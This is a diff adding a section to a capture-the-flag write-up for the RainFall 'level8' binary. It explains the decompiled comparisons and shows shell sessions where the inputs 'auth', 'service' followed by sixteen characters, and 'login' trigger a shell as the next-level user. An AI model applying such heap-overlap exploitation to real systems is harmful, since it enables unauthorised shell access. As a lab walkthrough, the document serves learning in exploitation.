@@ -163,3 +163,28 @@ undefined4 main(void)
   } while( true );
 }
 ```
+
+After inspecting the decompiled code we learn that our input is compared against multiple strings like ``auth ``, ``service``, ``reset`` and ``login``. If we use those, the memory addresses of the global variables ``auth `` and ``service`` are printed.
+
+```shell
+level8@RainFall:~$ ./level8
+(nil), (nil)
+auth
+0x804a008, (nil)
+service
+0x804a008, 0x804a018
+```
+
+We also learn from the instruction graph, that ``[eax + 0x20]`` must not be zero in order to trigger the else condition that will spawn a shell for us. This means we simply need to allocate ``auth `` first, followed by ``service`` with random values that are not zero. From previous allocations we already know that ``service`` is 16 bytes big and ``0x20`` is 32 bytes in decimal, which means we need at least 16 more characters after our ``service`` input that will be copied over by the ``strcpy``. Only then we can use the ``login``.
+
+```shell
+level8@RainFall:~$ ./level8
+(nil), (nil)
+auth
+0x804a008, (nil)
+service0123456789abcdef
+0x804a008, 0x804a018
+login
+$ whoami
+level9
+```
